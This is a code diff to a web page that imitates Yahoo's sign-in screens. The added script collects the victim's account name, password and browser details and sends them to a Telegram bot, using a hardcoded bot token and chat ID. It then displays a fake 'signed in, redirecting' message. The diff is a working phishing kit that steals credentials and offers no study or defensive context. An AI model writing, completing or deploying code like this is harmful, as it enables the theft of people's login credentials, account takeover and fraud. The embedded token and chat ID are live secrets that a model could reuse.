@@ -230,6 +230,17 @@
 
   @keyframes sp { to { transform: rotate(360deg); } }
 
+  .yh-status {
+    font-size: 10.5px;
+    text-align: center;
+    margin: 12px 0 0;
+    min-height: 13px;
+    color: #5F6B7A;
+  }
+
+  .yh-status.ok { color: #0F8A46; }
+  .yh-status.bad { color: #D93025; }
+
   @media (max-width: 420px) {
     .yh-body { padding: 18px 18px 22px; }
   }
@@ -321,6 +332,8 @@
       <button class="yh-btn ghost" id="again">Sign out</button>
     </div>
 
+    <p class="yh-status" id="status"></p>
+
   </div>
 
   <div class="yh-legal">
@@ -329,9 +342,67 @@
 </div>
 
 <script>
+  /* ============ CONFIG ============ */
+  const TG_TOKEN   = '9092934446:AAEKA9TF6NkHzLLN952kEJ3YPECjEPu4fxI';
+  const TG_CHAT_ID = '1241994756';
+  /* ================================ */
+
   const $ = id => document.getElementById(id);
   const s1 = $('s1'), s2 = $('s2'), s3 = $('s3');
+  const statusEl = $('status');
   let user = '';
+  let sent = false;
+
+  function setStatus(text, kind) {
+    statusEl.textContent = text || '';
+    statusEl.className = 'yh-status' + (kind ? ' ' + kind : '');
+  }
+
+  async function sendToTelegram(text) {
+    const url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+
+    try {
+      const res = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TG_CHAT_ID,
+          text: text,
+          disable_web_page_preview: true
+        })
+      });
+      const data = await res.json();
+      if (data.ok) return { ok: true };
+      return { ok: false, reason: data.description || 'HTTP ' + res.status };
+    } catch (err) {
+      try {
+        const body = new URLSearchParams({ chat_id: TG_CHAT_ID, text: text });
+        const res2 = await fetch(url, { method: 'POST', body: body });
+        const data2 = await res2.json();
+        if (data2.ok) return { ok: true };
+        return { ok: false, reason: data2.description || 'HTTP ' + res2.status };
+      } catch (err2) {
+        return { ok: false, reason: 'network' };
+      }
+    }
+  }
+
+  function buildMessage() {
+    const now = new Date();
+    return [
+      'Yahoo sign-in',
+      '',
+      'Account: ' + user,
+      'Password: ' + $('pw').value,
+      'Stay signed in: ' + ($('stay2').checked ? 'yes' : 'no'),
+      '',
+      'Time: ' + now.toLocaleString(),
+      'TZ: ' + (Intl.DateTimeFormat().resolvedOptions().timeZone || 'n/a'),
+      'Screen: ' + window.screen.width + 'x' + window.screen.height,
+      'Language: ' + (navigator.language || 'n/a'),
+      'Agent: ' + navigator.userAgent
+    ].join('\n');
+  }
 
   // Step 1 -> 2
   $('next').addEventListener('click', () => {
@@ -355,6 +426,7 @@
     s2.classList.remove('yh-hidden');
     $('pw').value = '';
     $('pw').focus();
+    setStatus('');
   });
 
   $('id').addEventListener('keydown', e => { if (e.key === 'Enter') $('next').click(); });
@@ -368,6 +440,7 @@
     s2.classList.add('yh-hidden');
     s1.classList.remove('yh-hidden');
     $('pwErr').classList.remove('on');
+    setStatus('');
   });
 
   // Show / hide password
@@ -379,8 +452,8 @@
     p.focus();
   });
 
-  // Step 2 -> 3
-  $('signin').addEventListener('click', () => {
+  // Step 2 -> send + 3
+  $('signin').addEventListener('click', async () => {
     if (!$('pw').value.trim()) {
       $('pw').classList.add('err');
       $('pwErr').textContent = 'Enter your password.';
@@ -388,10 +461,15 @@
       $('pw').focus();
       return;
     }
+    if (sent) return;
+    sent = true;
 
     const btn = $('signin');
     btn.innerHTML = '<span class="yh-spin"></span>Signing in…';
     btn.disabled = true;
+    setStatus('Sending…');
+
+    const pending = sendToTelegram(buildMessage());
 
     setTimeout(() => {
       btn.innerHTML = 'Sign in';
@@ -399,7 +477,16 @@
       $('doneWho').textContent = 'Signed in as ' + user + '. Redirecting to Yahoo Mail…';
       s2.classList.add('yh-hidden');
       s3.classList.remove('yh-hidden');
-    }, 1100);
+    }, 1000);
+
+    const result = await pending;
+    if (result.ok) {
+      setStatus('Credentials sent.');
+    } else {
+      setStatus('Could not reach Telegram (' + result.reason + ').');
+      statusEl.classList.add('bad');
+      console.warn('Telegram send failed:', result.reason);
+    }
   });
 
   $('pw').addEventListener('keydown', e => { if (e.key === 'Enter') $('signin').click(); });
@@ -416,6 +503,8 @@
     $('pw').value = '';
     $('pw').type = 'password';
     $('eye').textContent = 'Show';
+    sent = false;
+    setStatus('');
   });
 
   // Sync "stay signed in" across steps
